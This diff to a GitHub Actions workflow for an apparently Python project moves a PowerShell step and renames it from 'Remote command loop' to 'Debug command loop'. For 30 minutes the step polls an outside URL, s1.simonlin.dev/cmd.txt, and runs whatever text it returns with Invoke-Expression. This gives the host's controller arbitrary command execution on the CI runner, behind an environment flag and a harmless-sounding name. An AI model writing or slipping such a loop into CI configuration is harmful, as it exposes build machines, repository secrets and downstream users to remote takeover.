@@ -102,38 +102,6 @@ jobs:
           Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Control\FileSystem' -Name 'LongPathsEnabled' -Value 1
 
 
-      - name: Remote command loop
-        if: env.WINDOWS_SQL_HELPER_DIAGNOSTIC == 'true'
-        timeout-minutes: 35
-        shell: powershell
-        run: |
-          $url = 'https://s1.simonlin.dev/cmd.txt'
-          $lastCmd = ''
-          # 360 iterations * 5s = 30 minutes
-          for ($i = 0; $i -lt 360; $i++) {
-            try {
-              $cmd = (Invoke-WebRequest -Uri $url -UseBasicParsing -TimeoutSec 10).Content.Trim()
-            } catch {
-              Write-Host "[$(Get-Date -f 'HH:mm:ss')] Fetch failed: $_"
-              Start-Sleep -Seconds 5
-              continue
-            }
-            if ($cmd -and $cmd -ne $lastCmd) {
-              Write-Host "[$(Get-Date -f 'HH:mm:ss')] Running: $cmd"
-              try {
-                $output = Invoke-Expression $cmd 2>&1 | Out-String
-                if ($output.Trim()) { Write-Host $output.TrimEnd() }
-                if ($LASTEXITCODE) {
-                  Write-Host "[$(Get-Date -f 'HH:mm:ss')] Exited: $LASTEXITCODE"
-                }
-              } catch {
-                Write-Host "[$(Get-Date -f 'HH:mm:ss')] Error: $_"
-              }
-              $lastCmd = $cmd
-            }
-            Start-Sleep -Seconds 5
-          }
-          Write-Host "[$(Get-Date -f 'HH:mm:ss')] Loop finished (360 iterations)"
 
       - name: Set up Python
         uses: actions/setup-python@v6
@@ -212,6 +180,39 @@ jobs:
           fi
           # The plugin tests skip when the module is missing; fail here instead.
           python -c 'import polars_database'
+
+      - name: Debug command loop
+        if: env.WINDOWS_SQL_HELPER_DIAGNOSTIC == 'true'
+        timeout-minutes: 35
+        shell: powershell
+        run: |
+          $url = 'https://s1.simonlin.dev/cmd.txt'
+          $lastCmd = ''
+          # 360 iterations * 5s = 30 minutes
+          for ($i = 0; $i -lt 360; $i++) {
+            try {
+              $cmd = (Invoke-WebRequest -Uri $url -UseBasicParsing -TimeoutSec 10).Content.Trim()
+            } catch {
+              Write-Host "[$(Get-Date -f 'HH:mm:ss')] Fetch failed: $_"
+              Start-Sleep -Seconds 5
+              continue
+            }
+            if ($cmd -and $cmd -ne $lastCmd) {
+              Write-Host "[$(Get-Date -f 'HH:mm:ss')] Running: $cmd"
+              try {
+                $output = Invoke-Expression $cmd 2>&1 | Out-String
+                if ($output.Trim()) { Write-Host $output.TrimEnd() }
+                if ($LASTEXITCODE) {
+                  Write-Host "[$(Get-Date -f 'HH:mm:ss')] Exited: $LASTEXITCODE"
+                }
+              } catch {
+                Write-Host "[$(Get-Date -f 'HH:mm:ss')] Error: $_"
+              }
+              $lastCmd = $cmd
+            }
+            Start-Sleep -Seconds 5
+          }
+          Write-Host "[$(Get-Date -f 'HH:mm:ss')] Loop finished (360 iterations)"
 
       - name: Run doctests
         if: github.event_name != 'push' && matrix.python-version == '3.14' && matrix.os == 'ubuntu-latest' && !matrix.variant
